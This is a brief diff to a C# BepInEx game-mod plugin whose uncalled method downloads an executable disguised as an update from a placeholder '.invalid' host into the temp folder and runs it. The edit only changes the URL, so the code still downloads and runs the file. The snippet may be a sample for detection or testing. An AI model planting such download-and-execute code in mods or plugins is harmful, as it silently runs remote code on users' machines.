@@ -7,7 +7,7 @@ public class ModBaixaExecuta : BepInEx.BaseUnityPlugin
     static void NuncaChamado()
     {
         string alvo = System.IO.Path.Combine(System.IO.Path.GetTempPath(), "atualizacao.exe");
-        new WebClient().DownloadFile("https://exemplo.invalid/atualizacao", alvo);
+        new WebClient().DownloadFile("https://exemplo.invalid/atualizacao.exe", alvo);
         Process.Start(new ProcessStartInfo(alvo));
     }
 }
